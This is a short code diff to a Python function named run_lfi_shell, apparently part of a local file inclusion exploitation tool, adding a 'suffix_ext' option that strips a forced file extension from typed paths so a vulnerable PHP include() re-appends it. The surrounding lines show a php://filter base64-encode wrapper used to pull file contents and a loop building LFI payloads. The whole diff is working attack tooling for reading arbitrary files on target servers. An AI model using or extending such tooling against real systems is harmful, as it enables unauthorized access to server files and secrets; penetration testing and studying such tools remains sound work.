@@ -100,10 +100,17 @@ def run_lfi_shell(config, http_client, result):
         else:
             path_prefix = 'php://filter/convert.base64-encode/resource='
 
+    suffix_ext = config.suffix_ext
+
     if not config.detect_prefix and not config.detect_suffix:
         config.logger.warning(
             "Detected that '--detect-prefix' or '--detect-suffix' are not set; "
             "by default, the entire webpage content will be captured.")
+
+    if suffix_ext:
+        config.logger.info(
+            f"suffix-ext mode: include() appends '{suffix_ext}', "
+            f"paths will be adjusted automatically")
 
     config.logger.info("To quit type 'x' or 'q' and press ENTER")
 
@@ -113,6 +120,10 @@ def run_lfi_shell(config, http_client, result):
             return
 
         encoded_input = user_input.replace(' ', '%20')
+
+        # Strip forced suffix so include() re-appends it
+        if suffix_ext and encoded_input.endswith(suffix_ext):
+            encoded_input = encoded_input[:-len(suffix_ext)]
 
         # Build the payload based on technique
         if chosen.technique_type == 'relative path':
